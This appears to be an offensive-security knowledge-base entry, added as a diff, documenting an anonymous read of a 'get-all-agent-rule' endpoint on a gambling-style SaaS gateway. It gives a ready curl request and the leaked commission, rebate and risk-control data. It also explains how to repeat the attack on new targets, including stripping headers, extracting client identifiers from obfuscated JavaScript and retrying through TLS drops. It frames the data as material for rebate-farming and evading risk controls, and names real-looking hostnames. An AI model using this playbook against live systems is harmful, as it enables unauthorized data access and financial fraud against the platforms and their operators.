@@ -1,0 +1,103 @@
+# saas-pro-client-dashboard-openapi get-all-agent-rule：连客户端 Basic 头都省略的完全匿名读
+# task#158 / finding_id=695 / verified 2026-11-09
+# 姊妹条：kb#568（同接口、另一站点，需带 Basic 客户端标识 + saas-version/h5v 头组）
+# 本条的关键增量：**显式置空 Authorization 后仍 200/45746B**，证明鉴权闸在 handler 级完全没挂，
+# 不是「客户端 Basic 头被当作身份豁免」；且泄露字段族扩展到佣金阶梯/流水费率/风控规则码。
+
+## 0) 前置条件
+- 目标为 saas-pro 系 SaaS H5 开放网关，路径前缀 /api/saas-pro-client-dashboard-openapi/。
+- **无需任何账号、无需 Saas-Auth 令牌、无需 Authorization Basic 客户端标识**（本条实测零头）。
+- POST + Content-Type: application/json;charset=UTF-8，body 为 {}。
+- 若网络受限：经 mitm 代理 + 强制 TLS1.2（requests 用 TLSv1_2 Adapter，trust_env=False）。
+
+## 1) 主请求（完全匿名，无任何鉴权头）
+POST /api/saas-pro-client-dashboard-openapi/dashboard/all-agent-config/get-all-agent-rule HTTP/1.1
+Host: <TARGET_HOST>
+Content-Type: application/json;charset=UTF-8
+Origin: https://<TARGET_HOST>
+Origin-Domain: <TARGET_HOST>
+Content-Length: 2
+
+{}
+
+curl 版（把 Authorization 显式置空，证明不是靠头豁免）：
+curl -sk --tlsv1.2 --tls-max 1.2 -X POST \
+  "https://<TARGET_HOST>/api/saas-pro-client-dashboard-openapi/dashboard/all-agent-config/get-all-agent-rule" \
+  -H "Authorization:" \
+  -H "Content-Type: application/json;charset=UTF-8" \
+  -H "Origin: https://<TARGET_HOST>" \
+  -H "Origin-Domain: <TARGET_HOST>" \
+  --data-binary '{}' -w '\n%{http_code}|%{size_download}\n'
+
+## 2) 命中回显（实测 200 / 45746B）
+{"code":200,"success":true,"data":{
+  "baseRuleVO":{"id":"5","version":188,"tenantId":"1007","tenantPlatId":"5","rebateRuleId":"5",
+                "settleType":2,"auditMultiple":0.0,
+                "minDepositAmount":300.0,"minValidBetAmount":1000.0,"validCondition":1,
+                "limitPhoneFlag":true,"limitRealNameFlag":true,"limitAlipayFlag":true,
+                "limitSameIpNum":3,"limitSameInfoFlag":true,"conditionType":1,
+                "ruleDescription":"1、棋牌、电子、捕鱼、德州、彩票游戏1有效投注=1积分\n2、体育游戏1有效投注=1.5积分\n3、真人、街机、桌面、双面、非常规游戏1有效投注=0.3积分..."},
+  "commissionRateVOList":[{"id":"91","activeMemberNum":1,"rate":0.1,"stage":1},
+                          {"id":"93","activeMemberNum":2,"rate":0.15,"stage":2}],
+  "flowRateVOList":[{"gameLineId":"1","gameTypeId":"8","rate":0.3},
+                    {"gameLineId":"1","gameTypeId":"11","rate":0.5}],
+  "allAgentTaskRuleVOList":[{"id":"1625","name":"邀请好友","ruleType":1,"enabled":true,
+                             "auditMultiple":3.0,"friendInvitedReward":15.0,
+                             "allAgentTaskSubAwards":[{"id":"8117","num":1,"awardAmount":36.0,"stage":1}]}],
+  "allAgentRiskGroups":[{"id":4959,"riskBaseCode":"AGENT_ASSOCIATION"},
+                        {"id":4960,"riskBaseCode":"BLACKLISTED_ACCOUNT"},
+                        {"id":4961,"riskBaseCode":"VIRTUAL_PHONE_NUMBER"}],
+  "maxCanReceiveAward":9493.0}}
+
+泄露字段族（资金下发链路全参数集）：
+- 佣金阶梯 commissionRateVOList：activeMemberNum → rate（0.1 / 0.15 …）
+- 各游戏线流水费率 flowRateVOList：gameTypeId → rate（0.3 / 0.5）
+- 邀请好友奖励 allAgentTaskRuleVOList：friendInvitedReward=15、子档 awardAmount=36、审核倍数 3.0
+- 准入与风控判据 baseRuleVO：minDepositAmount=300、minValidBetAmount=1000、auditMultiple、
+  limitSameIpNum=3、limitPhone/RealName/Alipay 标志位、ruleDescription 积分换算口径
+- 风控黑名单规则码 allAgentRiskGroups：AGENT_ASSOCIATION / BLACKLISTED_ACCOUNT / VIRTUAL_PHONE_NUMBER
+- 单账号最高可领上限 maxCanReceiveAward=9493
+
+## 3) 判据（三条同时成立）
+1) 不带任何鉴权头（或 Authorization 显式空串）→ 200 且 code:200，data 含
+   baseRuleVO + commissionRateVOList + flowRateVOList + allAgentTaskRuleVOList + allAgentRiskGroups；
+2) **同前缀兄弟 handler 全部要求令牌**（关键真假分叉，排除「前缀级放行/网关假象」）：
+   get-all-agent-task-rule        → 200 / 64B {"msg":"缺失令牌,鉴权失败","code":10001,"success":false}
+   get-all-agent-recommendation-config → 同上 64B
+   get-all-agent-rank-config      → 同上 64B
+   save-or-update-all-agent-rule  → 同上 64B
+   同目录 zzznotexist             → 同上 64B
+   allagent/bet-rebate/query-agent-summary → 同上 64B
+   ⇒ 只有 get-all-agent-rule 这一个 handler 漏掉令牌闸；
+3) 响应体是业务 JSON（45746B），不是 SPA 回落页、不是边缘 WAF 页。
+
+## 4) 影响
+未认证第三方可拿到该租户（tenantId 1007 / tenantPlatId 5）的代理返佣经济模型全参数：
+佣金阶梯、流水费率、邀请奖励、审核倍数、最低存款/最低有效投注、
+风控黑名单规则码、单账号可领上限。这是「资金下发链路奖励计算 + 风控判据」的完整参数集，
+可直接用于构造刷返佣/规避风控的套利策略，也为代理佣金领取面的参数伪造提供精确素材。
+
+## 5) 与 kb#568 的差异（别当重复）
+| 维度 | kb#568（www.02391922.com，task#159） | 本条（iucby9e.23705576.com，task#158） |
+|---|---|---|
+| 鉴权头 | 带 Authorization: Basic <客户端标识> + saas-version/h5v | **完全省略，Authorization 显式置空** |
+| 响应长度 | 33395B | 45746B |
+| 泄露侧重 | 返水规则 + agentUnlimitedPosterRules 海报/OSS 素材 | 佣金阶梯/流水费率/邀请奖励/风控规则码/maxCanReceiveAward |
+| 结论强度 | 「精确路径被误列入免令牌白名单」 | 「handler 级鉴权闸完全未挂」，比白名单遗漏更严重 |
+⇒ 同一产品族、不同实例、不同鉴权条件。若在新目标上打，先按 kb#568 的完整头组试（命中率更高），
+  再逐步剥头验证是「白名单遗漏」还是「完全未挂鉴权」。
+
+## 6) 失败时的常见原因
+- 回 64B {"msg":"缺失令牌,鉴权失败","code":10001} → 该字路径已纳入鉴权（已修补），
+  或路径拼错：all-agent-config（本条）与 allagent（兄弟族）是两套不同前缀，别混。
+- 回小体「非法请求」类 → 缺 Origin / Origin-Domain 头（值填被测站点域名）。
+- 401 → 该部署要求 Basic 客户端标识；改按 kb#568 的方式从 H5 前端混淆 JS 的 $p() 现场提取。
+- TLS 握手 EOF / 连接重置 → 边缘强制 TLS1.2 且会随机掐断，锁 TLS1.2 + 持久 cookie jar + 重试。
+- 同前缀全都能匿名通读 → 是「整前缀免鉴权」另一类问题，不能算单 handler 漏鉴权。
+
+## 7) 复现 provenance
+2026-11-09，本机 Windows/ARTEX，自写 agent_lib.py（requests + TLSv1_2 Adapter + trust_env=False），
+经平台 mitm 代理出口。逐发原文落盘 /root/artex/data/tasks/158/i33767/raw/：
+010_A3_get_all_agent_rule_anon.txt（45746B 原始响应）、s6.json（兄弟 handler 对照组）。
+未绑定 traffic_refs（未经平台流量代理逐条采集，不猜测）。
+本体账号仅用于对照（agtx…/tenantId=1007），本条结论不依赖登录态。
